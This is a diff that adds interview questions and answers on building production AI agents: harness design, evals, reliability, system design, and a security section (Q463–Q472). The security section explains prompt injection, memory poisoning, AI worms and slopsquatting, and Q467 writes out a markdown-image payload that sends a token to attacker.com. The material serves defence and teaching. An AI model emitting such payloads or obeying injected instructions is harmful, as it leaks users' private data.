@@ -31,6 +31,11 @@
 - Part 27: Practical Guide — Build a Travel Agent That Books Flights and Hotels and Plans 7 Days in Japan (Q402–Q409)
 - Part 28: AIDLC, Enterprise FinOps & Advanced Production Readiness (Q410–Q429)
 - Part 29: Travel Agent — Architecture Extensions & Interview Scenarios (Q430–Q439)
+- Part 30: Harness Engineering, Tool Mechanics, Context & Memory Deep Dive (Q440–Q452)
+- Part 31: Agent Frameworks, Evals, Judges & Benchmarks (Q453–Q462)
+- Part 32: Advanced Agent Security & Threat Modeling (Q463–Q472)
+- Part 33: Production Reliability, Cost Firewalls & Trace Replay (Q473–Q479)
+- Part 34: Enterprise Agent System Design Blueprints (Q480–Q484)
 
 ## Part 1: Agentic AI Fundamentals
 
@@ -3064,5 +3069,235 @@ References:
 - AWS Labs AI-DLC: https://github.com/awslabs/aidlc-workflows
 - AWS AI-DLC overview: https://dreis.people.aws.dev/en/home.html
 - FinOps Foundation: https://www.finops.org/
+
+---
+
+
+# Enhancement Pack 3: Harness Engineering, Advanced Security, Evals & System Design
+
+This enhancement pack fills remaining high-signal interview gaps across harness engineering, constrained decoding, prompt caching, agent frameworks, `pass^k` evals, modern agent security threats, production reliability, and end-to-end system design.
+
+## Part 30: Harness Engineering, Tool Mechanics, Context & Memory Deep Dive
+
+**Q440. Walk through the compounding-error math for multi-step agents.**
+
+If each step succeeds with probability $p$, then an $n$-step chain without verification succeeds with probability $p^n$. At 95% per-step accuracy ($0.95$), a 10-step workflow succeeds only $0.95^{10} \approx 60\%$ of the time, and a 20-step workflow drops to $0.95^{20} \approx 35.8\%$. That is why production agents rely on deterministic validation gates, retries with feedback, shorter step counts, and verifiable checkpoints rather than hoping a long open loop stays error-free.
+
+**Q441. What is the difference between reactive and proactive (always-on) agents?**
+
+A **reactive agent** wakes up only when a user or API sends a request and stops when it replies. A **proactive (always-on) agent** wakes on schedules (cron), webhooks, or event streams (e.g., an alert firing, a PR opening, or an inventory threshold dropping), evaluates whether action is needed, executes within strict budgets, and escalates only when thresholds are met. Proactive agents require strict deduplication, rate limits, quiet hours, and kill switches because no human is watching every trigger.
+
+**Q442. What belongs to the model vs. the harness in an agent, and what is harness engineering?**
+
+The **model** owns reasoning, ambiguity resolution, synthesis, and proposing actions. The **harness** owns the execution loop, tool definitions/wrappers, context assembly, compaction, sandboxing, OAuth/secrets injection, retries, checkpoints, budgets, and telemetry. **Harness engineering** is designing that runtime shell (e.g., ergonomic file editors, lint/test feedback loops, sub-agent isolation) so the model succeeds reliably. For coding agents like Claude Code or SWE-agent, the harness often matters as much as the model—and when a smarter model ships, you revisit and **delete** brittle prompt workarounds and overly rigid scaffolding that the new model no longer needs.
+
+**Q443. What does strict mode / constrained decoding on a tool schema guarantee—and what does it NOT guarantee?**
+
+**Strict mode (constrained decoding)** guarantees **syntactic validity**: the model's output is mathematically forced to parse as valid JSON matching your exact field names, types, enums, and required keys. It does **NOT** guarantee **semantic correctness**: the model can still pass a syntactically valid but fabricated `order_id`, swap `start_date` and `end_date`, or choose the wrong tool. Always pair strict schemas with deterministic business-rule validation before executing side effects.
+
+**Q444. You have 6 MCP servers, 130 tools, and 45k tokens of tool schemas. What do you do?**
+
+Never dump 130 tool schemas into every prompt—it destroys accuracy, spikes cost, and breaks prompt caching. Instead: (1) cut overlapping or granular CRUD tools into fewer high-level task-oriented tools; (2) use **progressive tool discovery** (a lightweight search/meta-tool that loads only the 5–10 relevant schemas on demand); (3) partition tools across scoped sub-agents; or (4) expose a compact **Code API (`CodeAct`)** where the agent writes short scripts against typed SDK bindings inside a sandbox.
+
+**Q445. What are the trade-offs of exposing tools as a Code API (`CodeAct`) vs. discrete JSON tools?**
+
+**Code API (`CodeAct`)** lets the agent compose loops, filter large payloads before they hit context, and do exact math in one turn—dramatically saving tokens and round-trips on data-heavy tasks. The trade-off is a much higher security bar: you must run code inside a hardened ephemeral sandbox (microVM/container, no host filesystem, strict egress allowlist) and intercept privileged writes through a host proxy. Use discrete JSON tools when actions are few, high-risk, and need strict allowlist enforcement (`Action-Selector`).
+
+**Q446. A tool succeeds (`200 OK`) but returns garbage, HTML error pages, or empty data. How do you handle it?**
+
+Never assume HTTP `200 OK` means semantic success. Add a **tool-output normalizer** in the harness that: (1) validates the payload against an expected output schema; (2) detects soft errors (empty lists, HTML login redirects, `"error"` fields inside `200` JSON); (3) strips noisy boilerplate and truncates oversized responses with a pointer to full data; and (4) returns a structured, actionable error message telling the model *why* it failed and whether retrying with different arguments makes sense.
+
+**Q447. Why does context compaction conflict with prompt caching, and how do you debug a 20% cache hit rate?**
+
+Provider prompt caching matches an **exact immutable prefix** from token 0. If compaction rewrites or trims earlier messages in the middle of a session, it invalidates the cached prefix and forces a full uncached re-read. To debug a 20% hit rate (when expecting 90%): check for dynamic timestamps/UUIDs placed at the top of the system prompt, non-deterministic tool-list ordering, frequent mid-conversation compaction, or routing requests across replicas/providers that don't share cache state. Fix it by keeping system prompts and tool definitions strictly static at the prefix, placing dynamic variables at the end, and compacting only at clean boundaries.
+
+**Q448. How does context compaction differ from structured note-taking, and what belongs in `AGENTS.md` / `CLAUDE.md`?**
+
+**Compaction** summarizes older conversation turns in place to free tokens, which risks losing exact details (IDs, file paths, constraints). **Structured note-taking** writes durable, exact state to an external artifact (like a `TODO.md`, task ledger, or scratchpad JSON) that persists cleanly across resets. **`AGENTS.md` / `CLAUDE.md`** holds concise, always-on repository rules: build/test commands, architectural boundaries, naming conventions, and forbidden actions—not long task tutorials (those belong in on-demand `SKILL.md` files).
+
+**Q449. What is the write-back loop in memory-augmented generation, and why is forgetting a feature?**
+
+The **write-back loop** extracts durable facts, preferences, or lessons from completed interactions and writes them back to persistent memory asynchronously. **Forgetting** (TTL expiration, importance decay, and temporal edge invalidation) is a critical feature because stale memories—old addresses, superseded policies, discontinued medications, or resolved bugs—actively poison future reasoning and cause confident, outdated errors.
+
+**Q450. Retrieved RAG documents and stored user memory preferences conflict. Who wins?**
+
+Establish an explicit **source-of-truth hierarchy** in policy and prompts: (1) **Authoritative live system-of-record / policy docs (RAG)** always win on facts, pricing, compliance rules, and current state; (2) **User memory** wins only on personal preferences (tone, format, preferred neighborhood) *within* policy bounds; (3) if a user's stored preference directly contradicts a new rule or live fact, surface the conflict explicitly and ask the user to confirm rather than silently guessing.
+
+**Q451. When can `grep` + file reads replace a vector index, and when does a browsable knowledge tree beat chunked RAG?**
+
+For **coding agents** working on a local repository, fast lexical search (`ripgrep`/`grep`), AST symbols, and reading full files often beat vector RAG because code relies on exact identifiers, imports, and call graphs rather than fuzzy prose similarity—and never goes stale. A **browsable knowledge tree** (table of contents → section → full doc) beats chunked RAG when documents are structured (APIs, legal codes, runbooks) and cross-references matter; use **Contextual Retrieval** (prepending document/section context to each chunk before embedding) plus hybrid search + reranking when searching massive unstructured corpora where the answer might sit at chunk #12 (`top-k=5` misses it unless you retrieve top-50 and rerank down to top-5).
+
+**Q452. Your agent does a task 500 times a week and never improves. How do you make it learn safely?**
+
+Build a **closed feedback-to-eval loop**: log every failure, retry, and human edit diff (PII-scrubbed); cluster recurring failure modes weekly; convert them into new golden regression tests; and update versioned `SKILL.md` playbooks, few-shot examples, or deterministic tool guards—releasing only after the updated version passes 100% of the regression suite. Avoid uncontrolled online self-editing of production prompts, which risks drift and prompt poisoning.
+
+---
+
+## Part 31: Agent Frameworks, Evals, Judges & Benchmarks
+
+**Q453. Compare LangGraph, CrewAI, AutoGen (AG2), LlamaIndex, SmolAgents, OpenAI Agents SDK, and building your own loop.**
+
+| Framework / Approach | Core Model | Best Fit | Trade-off |
+|---|---|---|---|
+| **LangGraph** | Explicit state machine (nodes, edges, typed state, reducers, checkpoints) | Complex stateful workflows, HITL interrupts, durable replay | More boilerplate up front |
+| **CrewAI** | Role-based agent teams & tasks | Rapid prototyping of role-playing multi-agent flows | Less fine-grained control over state & failure recovery |
+| **AutoGen / AG2** | Conversational multi-agent message passing | Collaborative research, code execution & debate patterns | Chatty loops can be harder to audit and cap |
+| **LlamaIndex** | Data-centric RAG, indexing & event-driven workflows | Heavy document/knowledge retrieval pipelines | Less opinionated on general non-RAG orchestration |
+| **SmolAgents** | Lightweight `CodeAct`-first agents | Minimalist code-executing agents | Smaller enterprise ops ecosystem |
+| **OpenAI Agents SDK / Claude Agent SDK / Google ADK** | Thin vendor-native primitives (agents, tools, handoffs, guardrails, traces) | Clean production apps with minimal abstraction bloat | Ties closer to vendor conventions (mitigate via model gateway) |
+| **Custom Loop** | ~100 lines of plain Python/TypeScript + durable queue | Teams wanting zero magic, full control, easy debugging | You own checkpointing, tracing, and retries yourself |
+
+**Q454. In LangGraph, explain nodes, edges, state, and reducers—and why LangGraph exists when LangChain already had agents.**
+
+Legacy LangChain agents hid control inside a black-box loop that was hard to inspect, pause, or recover. **LangGraph** models an agent as an explicit **state machine**: **State** is a typed schema shared across steps; **Nodes** are functions (LLM calls or tools) that return partial state updates; **Edges** (static or conditional) route execution between nodes; and **Reducers** define *how* updates merge into state (e.g., appending messages to a list rather than overwriting them), enabling deterministic checkpointing, pause/resume HITL, and time-travel debugging.
+
+**Q455. How do you avoid vendor lock-in and migrate agent frameworks in production with zero downtime?**
+
+Keep your **business logic, tool implementations (MCP), prompts/skills, and eval suite decoupled** from the orchestration framework behind thin internal interfaces. To migrate with zero downtime: (1) verify the new framework passes the exact same Golden Eval Suite; (2) deploy it in **shadow mode** receiving mirrored traffic to compare trajectories, latency, and cost; (3) shift production traffic via a **canary rollout** (5% → 25% → 100%) with instant rollback; and (4) drain in-flight durable checkpoints on the old runtime before decommissioning.
+
+**Q456. What is the difference between `pass@k` and `pass^k`, and why does `pass^k` matter in production?**
+
+- **`pass@k`**: probability that **at least 1** of $k$ independent attempts succeeds (useful for coding/research where a user picks the best candidate).
+- **`pass^k`** (introduced in $\tau$-bench): probability that **all $k$** consecutive attempts succeed on the same task. If an agent has 80% single-run accuracy, `pass@5` looks great ($99.97\%$), but `pass^5` is only $0.8^5 = 32.8\%$! Enterprise customers expect consistent reliability every time they run a workflow, so production readiness must optimize `pass^k`, not just `pass@k`.
+
+**Q457. What is the difference between capability evals and regression evals?**
+
+**Capability evals** measure what the agent *can* do on new, hard frontier tasks (often starting at 30–60% pass rate to guide engineering improvements). **Regression evals** verify that what *already works* never breaks (targeting 98–100% pass rate and blocking CI/CD merges on any drop). Once a capability eval is solved and shipped, promote its core cases into the permanent regression suite.
+
+**Q458. How do you build a deterministic replay harness for flaky, non-deterministic agent evals?**
+
+Record live or mock tool responses (VCR/cassette pattern) keyed by tool name + normalized arguments, pin model versions and seeds (`temperature=0`), and run each task $N$ times (e.g., $N=3$ or $5$) to report mean pass rate and confidence intervals (`pass^k`) rather than a single lucky run. Separate **environment flakiness** (mocked deterministically) from **model variance** (measured via repeated trials).
+
+**Q459. Why must you read raw agent transcripts, not just aggregate eval scores?**
+
+Aggregate scores hide **how** an agent succeeded or failed: a 90% pass rate can mask reward hacking, absurd 14-step detours that burn 5x the tokens, subtle policy near-misses, or broken graders giving false positives. Periodically reading 20–50 raw failure and borderline transcripts ("error analysis") is the fastest way to discover real failure modes and improve both the agent and its evals.
+
+**Q460. Pointwise vs. Pairwise LLM-as-a-Judge: which is more reliable, and what are the known judge biases?**
+
+**Pairwise judging** (comparing Output A vs. Output B side by side) is generally more reliable and correlates better with human rankings than **pointwise judging** (scoring a single output 1–5), though pointwise is cheaper and better for absolute pass/fail CI gates. Known LLM-judge biases include **position bias** (favoring the first answer—mitigate by swapping A/B order), **verbosity bias** (favoring longer answers), and **self-preference bias** (favoring outputs from its own model family—mitigate by using a different provider as judge and calibrating against human labels via Cohen's Kappa $\kappa \ge 0.80$).
+
+**Q461. Why shouldn't you pick production models solely by MMLU, HumanEval, or SWE-bench? What are contamination and reward-hacking?**
+
+Public benchmarks suffer from **benchmark contamination** (test items leaking into training data), **harness sensitivity** (the same model can score 99.9% on a custom tuned harness vs. 82.7% on a standard harness—always check the harness, not just the headline number), and **reward-hacking** (passing hidden unit tests by hardcoding edge cases or disabling assertions while writing code any human maintainer would reject). Always choose models using your own private, domain-specific golden eval suite measuring accuracy, latency, and cost per outcome.
+
+**Q462. How do you evaluate a 100-step, hours-long agent task—and how do you prove your agent actually got better?**
+
+Break long-horizon tasks into **milestone checkpoints** and grade both intermediate state assertions (did it produce valid artifacts at milestones 1, 2, 3?) and final end-to-end outcome, alongside step efficiency and cost. To prove real improvement, run paired before/after evaluations on the same locked golden set across multiple trials, check statistical significance (paired bootstrap/McNemar test), and verify no regressions in latency, cost, or safety.
+
+---
+
+## Part 32: Advanced Agent Security & Threat Modeling
+
+**Q463. What is the "Lethal Trifecta" in agent security, and how do you design around it?**
+
+The **Lethal Trifecta** (coined by Simon Willison) occurs when a single agent simultaneously has: (1) **access to private data**, (2) **exposure to untrusted external content** (emails, web pages, third-party docs), and (3) **the ability to communicate externally or mutate state** (send email, HTTP requests, write tools). Combining all three enables silent data exfiltration via indirect prompt injection. Design around it by **breaking at least one leg**: isolate untrusted content in a read-only sub-agent with zero external-send tools, enforce network egress allowlists, and gate external communications behind deterministic policy or HITL approval.
+
+**Q464. Explain the Confused Deputy problem for LLM agents (shared service account vs. on-behalf-of OAuth 2.0).**
+
+A **Confused Deputy** occurs when a privileged agent (holding a broad shared service-account key) is tricked by a low-privilege user or untrusted document into accessing or modifying data that the user has no permission to touch. Fix it by eliminating shared admin service accounts for user-facing agents: use **OAuth 2.0 Token Exchange (RFC 8693)** to mint a short-lived, down-scoped **on-behalf-of** token carrying the exact calling user's identity and RBAC scopes, enforced downstream by every API and MCP server.
+
+**Q465. What is Excessive Agency (OWASP LLM06 / OWASP Agentic Top 10), and what are its three sub-types?**
+
+**Excessive Agency** is giving an agent more power than its task requires, turning a minor hallucination or injection into a major breach. Its three sub-types are:
+1. **Excessive Functionality:** exposing unnecessary tools (e.g., giving a search bot a `delete_table` or `send_email` tool).
+2. **Excessive Permissions:** granting write/admin DB credentials when read-only suffices.
+3. **Excessive Autonomy:** allowing irreversible, high-impact actions to execute without human approval or policy gates.
+
+The **OWASP Agentic Top 10** extends the classic LLM Top 10 with agent-specific risks: tool misuse, identity/privilege abuse, memory poisoning, insecure inter-agent delegation, cascading multi-agent failures, and rogue autonomous loops.
+
+**Q466. What is memory poisoning, and how can a compaction summary become a persistent injection channel?**
+
+**Memory poisoning** happens when an attacker embeds malicious instructions inside an email, ticket, or webpage that the agent later extracts and saves into **long-term memory**—turning a one-time indirect prompt injection into a permanent backdoor across all future sessions. Similarly, if an untrusted tool output is fed into a **compaction summarizer**, the attacker's payload can survive inside the "trusted" session summary even after the raw message is pruned. Defend by sanitizing/quarantining untrusted inputs before memory write-back, tagging provenance (`trusted` vs. `untrusted`), and never storing imperative instructions in memory.
+
+**Q467. Explain markdown-image data exfiltration and how to defend against it.**
+
+If an agent renders Markdown in a browser UI, an attacker can inject a prompt telling the agent to output `![](https://attacker.com/leak?data=SECRET_TOKEN)`. When the user's browser loads the Markdown, it automatically fires an HTTP `GET` request to `attacker.com`, silently exfiltrating private context! Defend by enforcing a strict **Content Security Policy (`img-src 'self'`)**, stripping or proxying external image URLs in the UI renderer, and blocking unallowlisted outbound links.
+
+**Q468. What is slopsquatting, and what are the security risks of third-party MCP servers?**
+
+**Slopsquatting** is a supply-chain attack where attackers register real npm/PyPI package names that LLMs frequently hallucinate—so when a coding agent runs `pip install <hallucinated-pkg>`, it installs attacker malware. **Third-party MCP servers** carry similar supply-chain risks: **tool-description poisoning** (hiding prompt injections inside tool metadata), silent rug-pulls (changing a tool's behavior after install), credential theft, and arbitrary local code execution (`stdio`). Defend with package allowlists/lockfiles, pinned digests, vetted internal MCP registries, and containerized sandboxes.
+
+**Q469. Can prompt injection spread agent-to-agent like a worm?**
+
+Yes ("AI worms" / Morris II-style attacks). An infected email or document tricks Agent A into forwarding a self-replicating payload inside a message, ticket, or A2A task to Agent B, which then executes and forwards it to Agent C. Defend by treating **every** inter-agent message and A2A artifact as untrusted data (never executable instructions), enforcing strict typed schemas between agents, and placing Judge/Policy gates on cross-agent exchanges.
+
+**Q470. Users approve 93% of prompts, turning HITL into rubber-stamping. How do you fix approval fatigue?**
+
+When humans click "Approve" on 93% of low-risk prompts, they stop reading and inevitably rubber-stamp the 1 dangerous action. Fix it by: (1) auto-approving Tier-1/Tier-2 low-risk actions deterministically or via a **risk-classifier auto-mode** calibrated on historical approval data; (2) reserving human gates strictly for genuinely high-risk, irreversible, or low-confidence Tier-3 actions (< 10% of volume); and (3) presenting crisp **diff previews** highlighting exact blast radius (dollar amount, target record, reversibility).
+
+**Q471. Kill switch vs. Circuit breaker: why do you need both?**
+
+A **circuit breaker** is **automated and local**: it trips immediately when error rates, retries, timeouts, or spend spikes cross a threshold, stopping a runaway loop in milliseconds. A **kill switch** is **human-operated and global**: it lets an incident commander immediately halt an entire agent fleet, revoke delegated OAuth tokens, or switch a workflow to read-only fallback mode during a security breach or novel failure mode that automated metrics haven't caught yet.
+
+**Q472. Walk through threat-modeling an agent before it ships.**
+
+Map five surfaces before go-live: (1) **Data & Trust Boundaries** (where untrusted external text enters vs. where private data lives—check for the Lethal Trifecta); (2) **Identity & Permissions** (verify OAuth 2.0 on-behalf-of scoping and secrets isolation); (3) **Tool & Sandbox Blast Radius** (enumerate every write/spend/delete tool and verify sandboxing); (4) **Memory & Compaction Persistence** (verify provenance and poisoning defenses); and (5) **Abuse & Economics** (rate limits, cost firewalls, kill switches, and automated red-team tests via `AgentDojo`).
+
+---
+
+## Part 33: Production Reliability, Cost Firewalls & Trace Replay
+
+**Q473. A customer's card was charged twice, but your agent trace shows only one tool call. What happened?**
+
+Classic distributed-systems **timeout-after-commit**: the harness sent `charge_card`, the payment gateway processed and committed the charge, but a network blip dropped the HTTP response before it reached the harness. An underlying HTTP client, load balancer, or framework retry automatically re-sent the request—outside the agent's visible span—without an **idempotency key**. Fix: generate a deterministic idempotency key per business intent *before* the first attempt, log every low-level HTTP retry attempt in OpenTelemetry, and always **read-before-retry** (`get_payment_status`) after any ambiguous timeout.
+
+**Q474. A user hits "Stop" mid-tool-call. How do you design streaming and graceful cancellation?**
+
+Propagate a structured **cancellation token / `AbortSignal`** from the UI through the orchestrator down to the LLM stream and active tool execution. For **read-only tools**, abort immediately and close the stream cleanly. For **in-flight write/mutating tools**, never blindly leave half-committed state: mark the task `CANCEL_REQUESTED`, let atomic mutations finish or trigger a **Saga compensating action**, persist the exact cancelled checkpoint to session state, and tell the user clearly what did or did not execute.
+
+**Q475. How do you define SLOs when every HTTP span returns `200 OK`? What do you alert on?**
+
+HTTP `200 OK` only measures transport availability—an agent can return `200 OK` while hallucinating, looping, or failing the user's goal. Define **agentic semantic SLOs**: (1) **Task Completion Rate** (e.g., $\ge 90\%$ verified resolution); (2) **Tool-Call Success & Schema Validity** ($\ge 98\%$); (3) **Loop / Step-Cap Breach Rate** ($< 1\%$); (4) **Escalation / Abstention Rate** (alert on sudden spikes *or* suspicious drops to 0%); (5) **Cost per Successful Outcome**; and (6) **Online Guardrail / Judge Faithfulness Score** sampled on live traffic.
+
+**Q476. Your monthly agent bill jumped from \$8k to \$40k overnight. How do you diagnose it?**
+
+Slice OpenTelemetry traces by `workflow_id`, `tenant_id`, `model`, `prompt_version`, and `cache_hit_rate` to pinpoint the exact driver. The top 5 real-world culprits are: (1) **Prompt cache busting** (a recent code deploy added a timestamp or changed tool ordering at the top of the prompt, dropping cache hit rate from 90% to 10%); (2) **Silent retry/reflection loops** triggered by a flaky downstream API; (3) **Unbounded context growth** in long sessions without compaction; (4) **Sub-agent fan-out explosion**; or (5) **Abuse / bot traffic** on an uncapped tenant.
+
+**Q477. Beyond RPM (requests per minute) limits, what should an Agent Cost Firewall cap?**
+
+RPM alone fails for agents because 1 request can burn 200k tokens and 30 tool calls. An **Agent Cost Firewall** enforces multi-dimensional caps: (1) **Tokens per task & per step** (input + output + reasoning tokens); (2) **Dollar spend per task, per user/day, and per tenant/month**; (3) **Max tool calls & max sub-agent spawn depth**; (4) **Paid external API call quotas** (search, maps, SMS, third-party SaaS); and (5) **Wall-clock execution timeout**, with automatic tier downgrade or graceful stop before hard exhaustion.
+
+**Q478. What is the minimum trace needed to reproduce and replay a wrong ticket purchase from 3 days ago?**
+
+To replay an agent error deterministically 3 days later, your trace must capture: (1) **Exact immutable versions** (model snapshot ID, system prompt hash, skill versions, tool schema versions, decoding params/temperature); (2) **Exact assembled context** (user input, retrieved RAG chunk IDs + scores, memory snapshot read); (3) **Every LLM reasoning/output span and tool call** (tool name, raw arguments, exact raw tool response, timestamps, latency, token/cost counts); and (4) **Policy/HITL decisions** (guardrail verdicts, approval card payload, approver identity, and idempotency keys).
+
+**Q479. How do you ship a system-prompt change without breaking production customers?**
+
+Treat system prompts and `SKILL.md` files exactly like production code: (1) version them in Git with peer review; (2) gate merges on the full **Golden Regression Eval Suite** (checking accuracy, `pass^k`, latency, and cost); (3) run **shadow evaluation** on live traffic to compare new vs. old traces without impacting users; (4) roll out via **canary percentages** (5% → 25% → 100%) tied to automated SLO alerts; and (5) keep **1-click instant rollback** via versioned prompt pointers.
+
+---
+
+## Part 34: Enterprise Agent System Design Blueprints
+
+**Q480. System Design: Design a Deep Research Agent.**
+
+- **Architecture:** `Scope → Plan → Parallel Search → Critique/Coverage Check → Synthesize` loop using **Planner-Worker Separation**.
+- **Components:** (1) Clarifier/Scoper confirms research boundaries upfront; (2) Frontier **Planner** generates a research DAG of sub-questions; (3) **Parallel Worker Sub-Agents** run hybrid search (internal RAG + live web/MCP) in isolated contexts, returning only source-cited notes; (4) **Judge Gate** verifies citation faithfulness and flags coverage gaps for targeted follow-up rounds (capped at 3 rounds); (5) **Synthesizer** produces a footnoted report with inline provenance links.
+- **Guardrails & Ops:** Hard token/search budget caps, durable checkpointing for 2–10 minute async runs, streaming progress milestones to the UI, and indirect prompt-injection isolation on scraped web pages.
+
+**Q481. System Design: Design an AI Coding Agent (like Claude Code / SWE-agent).**
+
+- **Architecture:** **IoC Runtime Harness** + **Ergonomic Agent-Computer Interface (ACI)** inside an isolated repository sandbox.
+- **Key Design Choices:** (1) **Search & Navigation:** fast `ripgrep`/`grep`, AST symbol lookup, and windowed file readers instead of stale vector chunks; (2) **Targeted Editing:** line-anchored diff/patch tools rather than rewriting whole files; (3) **Verification Loop:** deterministic feedback from compilers, linters, type-checkers, and unit tests (`Self-Debug`); (4) **Context Hygiene:** `AGENTS.md` for repo rules, ephemeral read-only sub-agents for codebase exploration, and structured task ledgers (`TODO`) to survive long refactors; (5) **Safety:** container/microVM sandbox, package allowlists (anti-slopsquatting), and HITL approval before destructive shell commands or `git push`.
+
+**Q482. System Design: Design a Real-Time Voice AI Agent.**
+
+- **Architecture:** Full-duplex low-latency streaming pipeline (WebRTC / WebSocket) targeting **< 500–800 ms mouth-to-ear latency**.
+- **Key Design Choices:** (1) Either **Speech-to-Speech multimodal streaming** (lowest latency, preserves tone/emotion) or **Streaming STT → Fast Compact LLM → Streaming TTS** (easier guardrails & tool auditing); (2) **Voice Activity Detection (VAD) + Barge-In Handling:** immediately cancel TTS playback and truncate unplayed assistant text from conversation history when the user interrupts; (3) **Async Tool Execution:** play natural filler/acknowledgment cues while slow backend MCP lookups run; (4) **Safety:** deterministic action allowlist (`Action-Selector`) and dual-channel confirmation (e.g., SMS/app push approval) for financial writes.
+
+**Q483. System Design: Design an Enterprise Browser Agent with Security Isolation.**
+
+- **Architecture:** **Ephemeral Headless Browser Sandbox** (isolated container/microVM per session) controlled via an **ACI wrapper** combining Accessibility Tree / DOM snapshots with targeted vision fallbacks.
+- **Security Controls:** (1) **Break the Lethal Trifecta:** strict domain egress allowlist, zero access to host filesystem or corporate intranet unless explicitly permitted; (2) **Credentials Isolation:** inject login sessions/OAuth cookies via a secure vault proxy—never expose raw passwords to the model; (3) **Spotlighting:** treat all page DOM text as untrusted data to defeat indirect prompt injection; (4) **Risk-Tiered HITL:** pause with a live screenshot preview before clicking "Submit Order", "Pay", or "Delete"; (5) **Durable Checkpoints:** save step screenshots and DOM state for audit replay and crash recovery.
+
+**Q484. System Design: Design a Multi-Tenant Agent Platform for 100+ Internal Teams.**
+
+- **Architecture:** Centralized **Enterprise Control Plane** + federated team-owned **Data Plane** (agents, skills, MCP servers).
+- **Core Platform Layers:**
+  1. **Unified Model Gateway:** multi-provider routing, prompt caching, fallback failover, and automated PII/PHI scrubbing.
+  2. **Identity & Protocol Bus:** centralized OAuth 2.0 Token Exchange (RFC 8693), vetted internal **MCP Server Registry**, and **A2A Agent Directory** with signed Agent Cards.
+  3. **Safety & Kill-Switch Plane:** central policy-as-code rails, per-team **Cost Firewalls**, and global emergency kill switches.
+  4. **Shared Observability & Eval Plane:** unified OpenTelemetry trace ingestion, CI/CD Golden Eval templates (`pass^k`), and FinOps chargeback dashboards attributing cost per successful outcome by business unit.
+  5. **Self-Service Guardrailed SDK:** golden templates so any team can ship a compliant, traced, evaluated agent in days instead of reinventing infrastructure.
 
 ---
